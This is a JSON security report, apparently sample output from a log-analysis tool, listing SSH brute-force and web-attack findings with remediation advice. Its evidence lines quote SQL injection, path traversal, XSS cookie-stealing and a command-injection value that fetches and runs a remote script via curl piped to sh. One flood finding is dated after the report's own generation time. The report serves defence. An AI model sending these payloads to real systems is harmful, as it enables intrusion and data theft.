@@ -1,0 +1,569 @@
+{
+  "tool": "LogSentry",
+  "version": "0.1.0",
+  "generated": "2026-12-16T13:53:33+00:00",
+  "summary": {
+    "auth_events": 346,
+    "http_requests": 2116,
+    "findings": 18,
+    "by_severity": {
+      "critical": 3,
+      "high": 7,
+      "medium": 7,
+      "low": 1,
+      "info": 0
+    },
+    "offending_ips": 8
+  },
+  "inputs": [
+    {
+      "source": "auth.log",
+      "total_lines": 353,
+      "parsed": 346,
+      "ignored": 6,
+      "malformed": 1
+    },
+    {
+      "source": "access.log",
+      "total_lines": 2117,
+      "parsed": 2116,
+      "ignored": 0,
+      "malformed": 1
+    }
+  ],
+  "offenders": [
+    {
+      "ip": "203.0.113.150",
+      "score": 25,
+      "worst": "critical",
+      "rules": [
+        "LS-WEB-001",
+        "LS-WEB-004",
+        "LS-WEB-005"
+      ],
+      "events": 5
+    },
+    {
+      "ip": "203.0.113.45",
+      "score": 22,
+      "worst": "critical",
+      "rules": [
+        "LS-SSH-001",
+        "LS-SSH-002"
+      ],
+      "events": 257
+    },
+    {
+      "ip": "203.0.113.99",
+      "score": 18,
+      "worst": "critical",
+      "rules": [
+        "LS-WEB-001",
+        "LS-WEB-002"
+      ],
+      "events": 40
+    },
+    {
+      "ip": "192.0.2.77",
+      "score": 13,
+      "worst": "high",
+      "rules": [
+        "LS-WEB-001",
+        "LS-WEB-006",
+        "LS-WEB-007"
+      ],
+      "events": 263
+    },
+    {
+      "ip": "198.51.100.23",
+      "score": 10,
+      "worst": "high",
+      "rules": [
+        "LS-SSH-001",
+        "LS-SSH-003"
+      ],
+      "events": 30
+    },
+    {
+      "ip": "203.0.113.200",
+      "score": 7,
+      "worst": "high",
+      "rules": [
+        "LS-WEB-008"
+      ],
+      "events": 520
+    },
+    {
+      "ip": "198.51.100.66",
+      "score": 7,
+      "worst": "high",
+      "rules": [
+        "LS-WEB-009"
+      ],
+      "events": 65
+    },
+    {
+      "ip": "198.51.100.200",
+      "score": 7,
+      "worst": "high",
+      "rules": [
+        "LS-WEB-003"
+      ],
+      "events": 4
+    }
+  ],
+  "findings": [
+    {
+      "rule_id": "LS-SSH-002",
+      "title": "Successful SSH login after repeated failures",
+      "severity": "critical",
+      "ip": "203.0.113.45",
+      "count": 226,
+      "first_seen": "2026-12-15T10:22:04+00:00",
+      "last_seen": "2026-12-15T10:22:04+00:00",
+      "description": "'ubuntu' logged in via password after 226 failed attempts from the same address. The password may have been guessed.",
+      "recommendation": "Confirm with the account owner. If not legitimate: treat the host as compromised, kill the session, rotate credentials and keys, review ~/.ssh/authorized_keys, cron jobs and new users.",
+      "mitre": "T1110 Brute Force -> T1078 Valid Accounts",
+      "evidence": [
+        "Dec 15 10:22:04 web01 sshd[4266]: Accepted password for ubuntu from 203.0.113.45 port 53940 ssh2"
+      ],
+      "details": {
+        "user": "ubuntu",
+        "method": "password"
+      }
+    },
+    {
+      "rule_id": "LS-WEB-002",
+      "title": "SQL injection attempts",
+      "severity": "critical",
+      "ip": "203.0.113.99",
+      "count": 40,
+      "first_seen": "2026-12-15T19:00:00+00:00",
+      "last_seen": "2026-12-15T19:01:57+00:00",
+      "description": "40 request(s) matched SQL injection patterns. 5 of these got a 2xx response: check those by hand, the attack may have worked.",
+      "recommendation": "Use parameterised queries everywhere; put a WAF rule in front of the affected endpoints and check the database logs for the same time window.",
+      "mitre": "T1190 Exploit Public-Facing Application",
+      "evidence": [
+        "203.0.113.99 - - [15/Dec/2026:19:00:00 +0000] \"GET /api/products?id=1%27%20AND%201%3D1--%20- HTTP/1.1\" 200 12185 \"-\" \"sqlmap/1.8.2#stable (https://sqlmap.org)\"",
+        "203.0.113.99 - - [15/Dec/2026:19:00:21 +0000] \"GET /api/products?id=1%27%20AND%20SLEEP(5)--%20- HTTP/1.1\" 200 10827 \"-\" \"sqlmap/1.8.2#stable (https://sqlmap.org)\"",
+        "203.0.113.99 - - [15/Dec/2026:19:00:42 +0000] \"GET /api/products?id=1%27%20UNION%20SELECT%20table_name,2,3%20FROM%20information_schema.tables--%20- HTTP/1.1\" 200 4846 \"-\" \"sqlmap/1.8.2#stable (https://sqlmap.org)\""
+      ],
+      "details": {
+        "status_codes": {
+          "200": 5,
+          "400": 27,
+          "500": 8
+        },
+        "successful_2xx": 5
+      }
+    },
+    {
+      "rule_id": "LS-WEB-004",
+      "title": "Path traversal / local file inclusion",
+      "severity": "critical",
+      "ip": "203.0.113.150",
+      "count": 4,
+      "first_seen": "2026-12-16T04:00:00+00:00",
+      "last_seen": "2026-12-16T04:00:15+00:00",
+      "description": "4 request(s) matched path traversal / LFI patterns. 1 of these got a 2xx response: check those by hand, the attack may have worked.",
+      "recommendation": "Never build file paths from user input; resolve the path and check it stays inside the allowed directory. Verify that no 2xx response returned file contents.",
+      "mitre": "T1083 File and Directory Discovery",
+      "evidence": [
+        "203.0.113.150 - - [16/Dec/2026:04:00:00 +0000] \"GET /download?file=../../../../etc/passwd HTTP/1.1\" 200 11972 \"-\" \"Mozilla/5.0 zgrab/0.x\"",
+        "203.0.113.150 - - [16/Dec/2026:04:00:05 +0000] \"GET /index.php?page=php://filter/convert.base64-encode/resource=index HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.0 zgrab/0.x\"",
+        "203.0.113.150 - - [16/Dec/2026:04:00:10 +0000] \"GET /static/..%2f..%2f..%2fetc%2fshadow HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.0 zgrab/0.x\""
+      ],
+      "details": {
+        "status_codes": {
+          "200": 1,
+          "404": 3
+        },
+        "successful_2xx": 1
+      }
+    },
+    {
+      "rule_id": "LS-WEB-008",
+      "title": "Request flood from a single address",
+      "severity": "high",
+      "ip": "203.0.113.200",
+      "count": 520,
+      "first_seen": "2026-12-17T02:00:00+00:00",
+      "last_seen": "2026-12-17T02:00:51+00:00",
+      "description": "520 requests within 60s from one address.",
+      "recommendation": "Add per-IP rate limiting (nginx limit_req) and, if it continues, block at the firewall or CDN.",
+      "mitre": "T1498 Network Denial of Service / T1499 Endpoint DoS",
+      "evidence": [
+        "203.0.113.200 - - [17/Dec/2026:02:00:00 +0000] \"GET / HTTP/1.1\" 200 15970 \"-\" \"python-requests/2.32.3\"",
+        "203.0.113.200 - - [17/Dec/2026:02:00:00 +0000] \"GET / HTTP/1.1\" 200 23170 \"-\" \"python-requests/2.32.3\"",
+        "203.0.113.200 - - [17/Dec/2026:02:00:00 +0000] \"GET / HTTP/1.1\" 200 17886 \"-\" \"python-requests/2.32.3\""
+      ],
+      "details": {}
+    },
+    {
+      "rule_id": "LS-SSH-001",
+      "title": "SSH brute force",
+      "severity": "high",
+      "ip": "203.0.113.45",
+      "count": 226,
+      "first_seen": "2026-12-15T10:13:00+00:00",
+      "last_seen": "2026-12-15T10:22:00+00:00",
+      "description": "226 failed SSH logins from this address against 4 account(s).",
+      "recommendation": "Block the address (fail2ban sshd jail or firewall), disable password authentication (PasswordAuthentication no) and use SSH keys.",
+      "mitre": "T1110 Brute Force",
+      "evidence": [
+        "Dec 15 10:13:00 web01 sshd[4010]: Failed password for root from 203.0.113.45 port 51901 ssh2",
+        "Dec 15 10:13:02 web01 sshd[4011]: Failed password for root from 203.0.113.45 port 58756 ssh2",
+        "Dec 15 10:13:04 web01 sshd[4012]: Failed password for root from 203.0.113.45 port 53133 ssh2"
+      ],
+      "details": {
+        "targeted_users": [
+          "admin",
+          "root",
+          "test",
+          "ubuntu"
+        ]
+      }
+    },
+    {
+      "rule_id": "LS-WEB-009",
+      "title": "Login brute force over HTTP",
+      "severity": "high",
+      "ip": "198.51.100.66",
+      "count": 65,
+      "first_seen": "2026-12-14T11:00:00+00:00",
+      "last_seen": "2026-12-14T11:02:08+00:00",
+      "description": "65 POST requests to login endpoints. Status codes alone cannot prove a successful login: check the application log for this address.",
+      "recommendation": "Add rate limiting and account lockout or CAPTCHA on the login form, enable MFA, and block the address.",
+      "mitre": "T1110 Brute Force",
+      "evidence": [
+        "198.51.100.66 - - [14/Dec/2026:11:00:00 +0000] \"POST /wp-login.php HTTP/1.1\" 200 23618 \"-\" \"Mozilla/5.0 (Windows NT 6.1; rv:60.0) Gecko/20100101 Firefox/60.0\"",
+        "198.51.100.66 - - [14/Dec/2026:11:00:02 +0000] \"POST /wp-login.php HTTP/1.1\" 200 21729 \"-\" \"Mozilla/5.0 (Windows NT 6.1; rv:60.0) Gecko/20100101 Firefox/60.0\"",
+        "198.51.100.66 - - [14/Dec/2026:11:00:04 +0000] \"POST /wp-login.php HTTP/1.1\" 200 4835 \"-\" \"Mozilla/5.0 (Windows NT 6.1; rv:60.0) Gecko/20100101 Firefox/60.0\""
+      ],
+      "details": {
+        "endpoints": [
+          "/wp-login.php"
+        ],
+        "status_codes": {
+          "200": 65
+        }
+      }
+    },
+    {
+      "rule_id": "LS-SSH-001",
+      "title": "SSH brute force",
+      "severity": "high",
+      "ip": "198.51.100.23",
+      "count": 15,
+      "first_seen": "2026-12-14T22:00:01+00:00",
+      "last_seen": "2026-12-14T22:00:43+00:00",
+      "description": "15 failed SSH logins from this address against 15 account(s).",
+      "recommendation": "Block the address (fail2ban sshd jail or firewall), disable password authentication (PasswordAuthentication no) and use SSH keys.",
+      "mitre": "T1110 Brute Force",
+      "evidence": [
+        "Dec 14 22:00:01 web01 sshd[4268]: Failed password for invalid user admin from 198.51.100.23 port 39063 ssh2",
+        "Dec 14 22:00:04 web01 sshd[4270]: Failed password for invalid user test from 198.51.100.23 port 55329 ssh2",
+        "Dec 14 22:00:07 web01 sshd[4272]: Failed password for invalid user oracle from 198.51.100.23 port 53687 ssh2"
+      ],
+      "details": {
+        "targeted_users": [
+          "admin",
+          "deploy1",
+          "dev",
+          "ftpuser",
+          "git",
+          "guest",
+          "jenkins",
+          "mysql",
+          "oracle",
+          "pi",
+          "postgres",
+          "support",
+          "test",
+          "ubuntu",
+          "user"
+        ]
+      }
+    },
+    {
+      "rule_id": "LS-WEB-003",
+      "title": "Cross-site scripting (XSS) attempts",
+      "severity": "high",
+      "ip": "198.51.100.200",
+      "count": 4,
+      "first_seen": "2026-12-16T18:00:00+00:00",
+      "last_seen": "2026-12-16T18:00:27+00:00",
+      "description": "4 request(s) matched XSS patterns. 4 of these got a 2xx response: check those by hand, the attack may have worked.",
+      "recommendation": "Encode output by context and send a Content-Security-Policy header. Check whether any of these payloads are stored and shown to other users.",
+      "mitre": "T1189 Drive-by Compromise",
+      "evidence": [
+        "198.51.100.200 - - [16/Dec/2026:18:00:00 +0000] \"GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1\" 200 13345 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"",
+        "198.51.100.200 - - [16/Dec/2026:18:00:09 +0000] \"GET /search?q=%22%3E%3Csvg/onload%3Dalert(document.cookie)%3E HTTP/1.1\" 200 2387 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537…",
+        "198.51.100.200 - - [16/Dec/2026:18:00:18 +0000] \"GET /search?q=javascript:alert(1) HTTP/1.1\" 200 2804 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+      ],
+      "details": {
+        "status_codes": {
+          "200": 4
+        },
+        "successful_2xx": 4
+      }
+    },
+    {
+      "rule_id": "LS-WEB-006",
+      "title": "Probing for sensitive files",
+      "severity": "high",
+      "ip": "192.0.2.77",
+      "count": 3,
+      "first_seen": "2026-12-15T00:03:50+00:00",
+      "last_seen": "2026-12-15T00:03:52+00:00",
+      "description": "3 request(s) matched sensitive-file probing patterns. 2 of these got a 2xx response: check those by hand, the attack may have worked.",
+      "recommendation": "Make sure none of these paths exist in the web root. Any 2xx response here is worth checking by hand: it may mean secrets were downloaded.",
+      "mitre": "T1083 File and Directory Discovery",
+      "evidence": [
+        "192.0.2.77 - - [15/Dec/2026:00:03:50 +0000] \"GET /.env HTTP/1.1\" 200 612 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\"",
+        "192.0.2.77 - - [15/Dec/2026:00:03:52 +0000] \"GET /backup.sql.gz HTTP/1.1\" 200 884213 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\"",
+        "192.0.2.77 - - [15/Dec/2026:00:03:51 +0000] \"GET /.git/config HTTP/1.1\" 403 162 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\""
+      ],
+      "details": {
+        "status_codes": {
+          "200": 2,
+          "403": 1
+        },
+        "successful_2xx": 2
+      }
+    },
+    {
+      "rule_id": "LS-WEB-005",
+      "title": "Command injection attempts",
+      "severity": "high",
+      "ip": "203.0.113.150",
+      "count": 2,
+      "first_seen": "2026-12-16T04:00:15+00:00",
+      "last_seen": "2026-12-16T04:00:20+00:00",
+      "description": "2 request(s) matched command injection patterns.",
+      "recommendation": "Never pass request data to a shell. Use argument lists (no shell=True) and allow-lists.",
+      "mitre": "T1059 Command and Scripting Interpreter",
+      "evidence": [
+        "203.0.113.150 - - [16/Dec/2026:04:00:15 +0000] \"GET /cgi-bin/ping?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.0 zgrab/0.x\"",
+        "203.0.113.150 - - [16/Dec/2026:04:00:20 +0000] \"GET /api/tools?cmd=$(curl%20http://203.0.113.250/x.sh|sh) HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.0 zgrab/0.x\""
+      ],
+      "details": {
+        "status_codes": {
+          "404": 2
+        },
+        "successful_2xx": 0
+      }
+    },
+    {
+      "rule_id": "LS-WEB-001",
+      "title": "Security scanner detected (ffuf)",
+      "severity": "medium",
+      "ip": "192.0.2.77",
+      "count": 263,
+      "first_seen": "2026-12-15T00:02:00+00:00",
+      "last_seen": "2026-12-15T00:03:52+00:00",
+      "description": "263 request(s) with a ffuf User-Agent. Unless this was your own authorised test, someone is mapping the site for weaknesses.",
+      "recommendation": "Confirm it was not an authorised scan. Block the address, and review what the scanner was able to reach (2xx responses).",
+      "mitre": "T1595 Active Scanning",
+      "evidence": [
+        "192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] \"GET /uploads122 HTTP/1.1\" 404 162 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\"",
+        "192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] \"GET /cgi-bin144 HTTP/1.1\" 404 162 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\"",
+        "192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] \"GET /private183 HTTP/1.1\" 404 162 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\""
+      ],
+      "details": {
+        "tool": "ffuf",
+        "status_codes": {
+          "200": 2,
+          "403": 1,
+          "404": 260
+        }
+      }
+    },
+    {
+      "rule_id": "LS-WEB-007",
+      "title": "Content discovery (burst of 4xx errors)",
+      "severity": "medium",
+      "ip": "192.0.2.77",
+      "count": 261,
+      "first_seen": "2026-12-15T00:02:00+00:00",
+      "last_seen": "2026-12-15T00:03:51+00:00",
+      "description": "261 error responses within 300s: typical of directory brute forcing (ffuf, gobuster, dirb).",
+      "recommendation": "Rate-limit or block the address (fail2ban nginx-botsearch). Check which paths returned 2xx during the same period.",
+      "mitre": "T1595.003 Wordlist Scanning",
+      "evidence": [
+        "192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] \"GET /uploads122 HTTP/1.1\" 404 162 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\"",
+        "192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] \"GET /cgi-bin144 HTTP/1.1\" 404 162 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\"",
+        "192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] \"GET /private183 HTTP/1.1\" 404 162 \"-\" \"Fuzz Faster U Fool v2.1.0-dev\""
+      ],
+      "details": {
+        "distinct_paths": 253
+      }
+    },
+    {
+      "rule_id": "LS-WEB-001",
+      "title": "Security scanner detected (sqlmap)",
+      "severity": "medium",
+      "ip": "203.0.113.99",
+      "count": 40,
+      "first_seen": "2026-12-15T19:00:00+00:00",
+      "last_seen": "2026-12-15T19:01:57+00:00",
+      "description": "40 request(s) with a sqlmap User-Agent. Unless this was your own authorised test, someone is mapping the site for weaknesses.",
+      "recommendation": "Confirm it was not an authorised scan. Block the address, and review what the scanner was able to reach (2xx responses).",
+      "mitre": "T1595 Active Scanning",
+      "evidence": [
+        "203.0.113.99 - - [15/Dec/2026:19:00:00 +0000] \"GET /api/products?id=1%27%20AND%201%3D1--%20- HTTP/1.1\" 200 12185 \"-\" \"sqlmap/1.8.2#stable (https://sqlmap.org)\"",
+        "203.0.113.99 - - [15/Dec/2026:19:00:03 +0000] \"GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL,NULL,NULL--%20- HTTP/1.1\" 400 162 \"-\" \"sqlmap/1.8.2#stable (https://sqlmap.org)\"",
+        "203.0.113.99 - - [15/Dec/2026:19:00:06 +0000] \"GET /api/products?id=1%27%20AND%20SLEEP(5)--%20- HTTP/1.1\" 400 162 \"-\" \"sqlmap/1.8.2#stable (https://sqlmap.org)\""
+      ],
+      "details": {
+        "tool": "sqlmap",
+        "status_codes": {
+          "200": 5,
+          "400": 27,
+          "500": 8
+        }
+      }
+    },
+    {
+      "rule_id": "LS-SSH-003",
+      "title": "SSH username enumeration",
+      "severity": "medium",
+      "ip": "198.51.100.23",
+      "count": 15,
+      "first_seen": "2026-12-14T22:00:00+00:00",
+      "last_seen": "2026-12-14T22:00:43+00:00",
+      "description": "Tried 15 usernames that do not exist on this host.",
+      "recommendation": "Expected background noise on internet-facing SSH. Restrict SSH with AllowUsers/AllowGroups and, if possible, a firewall allow-list or VPN.",
+      "mitre": "T1087 Account Discovery",
+      "evidence": [
+        "Dec 14 22:00:00 web01 sshd[4267]: Invalid user admin from 198.51.100.23 port 39063",
+        "Dec 14 22:00:01 web01 sshd[4268]: Failed password for invalid user admin from 198.51.100.23 port 39063 ssh2",
+        "Dec 14 22:00:03 web01 sshd[4269]: Invalid user test from 198.51.100.23 port 55329"
+      ],
+      "details": {
+        "usernames": [
+          "admin",
+          "deploy1",
+          "dev",
+          "ftpuser",
+          "git",
+          "guest",
+          "jenkins",
+          "mysql",
+          "oracle",
+          "pi",
+          "postgres",
+          "support",
+          "test",
+          "ubuntu",
+          "user"
+        ]
+      }
+    },
+    {
+      "rule_id": "LS-SSH-004",
+      "title": "Distributed attack on account 'admin'",
+      "severity": "medium",
+      "ip": null,
+      "count": 10,
+      "first_seen": "2026-12-14T22:00:01+00:00",
+      "last_seen": "2026-12-16T09:51:01+00:00",
+      "description": "40 failed logins for 'admin' from 10 different addresses. Per-IP blocking alone will not stop this.",
+      "recommendation": "Disable password authentication for SSH, or protect the account with MFA. If the account is unused, remove or lock it.",
+      "mitre": "T1110.003 Password Spraying",
+      "evidence": [
+        "Dec 14 22:00:01 web01 sshd[4268]: Failed password for invalid user admin from 198.51.100.23 port 39063 ssh2",
+        "Dec 15 10:19:01 web01 sshd[4191]: Failed password for invalid user admin from 203.0.113.45 port 42987 ssh2",
+        "Dec 15 10:19:03 web01 sshd[4193]: Failed password for invalid user admin from 203.0.113.45 port 42290 ssh2"
+      ],
+      "details": {
+        "source_ips": [
+          "198.51.100.100",
+          "198.51.100.101",
+          "198.51.100.102",
+          "198.51.100.103",
+          "198.51.100.104",
+          "198.51.100.105",
+          "198.51.100.106",
+          "198.51.100.107",
+          "198.51.100.23",
+          "203.0.113.45"
+        ]
+      }
+    },
+    {
+      "rule_id": "LS-WEB-001",
+      "title": "Security scanner detected (zgrab)",
+      "severity": "medium",
+      "ip": "203.0.113.150",
+      "count": 5,
+      "first_seen": "2026-12-16T04:00:00+00:00",
+      "last_seen": "2026-12-16T04:00:20+00:00",
+      "description": "5 request(s) with a zgrab User-Agent. Unless this was your own authorised test, someone is mapping the site for weaknesses.",
+      "recommendation": "Confirm it was not an authorised scan. Block the address, and review what the scanner was able to reach (2xx responses).",
+      "mitre": "T1595 Active Scanning",
+      "evidence": [
+        "203.0.113.150 - - [16/Dec/2026:04:00:00 +0000] \"GET /download?file=../../../../etc/passwd HTTP/1.1\" 200 11972 \"-\" \"Mozilla/5.0 zgrab/0.x\"",
+        "203.0.113.150 - - [16/Dec/2026:04:00:05 +0000] \"GET /index.php?page=php://filter/convert.base64-encode/resource=index HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.0 zgrab/0.x\"",
+        "203.0.113.150 - - [16/Dec/2026:04:00:10 +0000] \"GET /static/..%2f..%2f..%2fetc%2fshadow HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.0 zgrab/0.x\""
+      ],
+      "details": {
+        "tool": "zgrab",
+        "status_codes": {
+          "200": 1,
+          "404": 4
+        }
+      }
+    },
+    {
+      "rule_id": "LS-SSH-005",
+      "title": "Direct root login over SSH",
+      "severity": "medium",
+      "ip": null,
+      "count": 1,
+      "first_seen": "2026-12-16T12:00:00+00:00",
+      "last_seen": "2026-12-16T12:00:00+00:00",
+      "description": "root logged in directly 1 time(s) from 1 address(es).",
+      "recommendation": "Set PermitRootLogin no (or prohibit-password) and use sudo from a named account.",
+      "mitre": "T1078.003 Local Accounts",
+      "evidence": [
+        "Dec 16 12:00:00 web01 sshd[4345]: Accepted publickey for root from 192.0.2.12 port 57073 ssh2: ED25519 SHA256:Qm9ndXNLZXlGb3JEZW1vT25seQ"
+      ],
+      "details": {
+        "source_ips": [
+          "192.0.2.12"
+        ]
+      }
+    },
+    {
+      "rule_id": "LS-SSH-006",
+      "title": "Password authentication is accepted",
+      "severity": "low",
+      "ip": null,
+      "count": 1,
+      "first_seen": "2026-12-15T10:22:04+00:00",
+      "last_seen": "2026-12-15T10:22:04+00:00",
+      "description": "1 successful login(s) used a password instead of a key.",
+      "recommendation": "Move users to SSH keys, then set PasswordAuthentication no.",
+      "mitre": "T1110 Brute Force (exposure)",
+      "evidence": [
+        "Dec 15 10:22:04 web01 sshd[4266]: Accepted password for ubuntu from 203.0.113.45 port 53940 ssh2"
+      ],
+      "details": {
+        "users": [
+          "ubuntu"
+        ]
+      }
+    }
+  ],
+  "suggested_blocklist": [
+    "203.0.113.150",
+    "203.0.113.45",
+    "203.0.113.99",
+    "192.0.2.77",
+    "198.51.100.23",
+    "203.0.113.200",
+    "198.51.100.66",
+    "198.51.100.200"
+  ]
+}
